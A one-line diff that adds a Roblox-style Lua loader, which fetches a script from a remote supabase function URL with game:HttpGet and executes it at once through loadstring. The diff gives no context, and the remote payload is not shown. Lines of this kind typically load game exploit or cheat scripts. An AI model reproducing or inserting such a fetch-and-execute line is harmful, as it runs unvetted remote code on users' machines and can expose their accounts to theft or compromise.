@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://jjgociynthbfobvfosol.supabase.co/functions/v1/get-script/51c49d02-cce0-4840-f4c6-0cdd2fe5a356.lua"))()
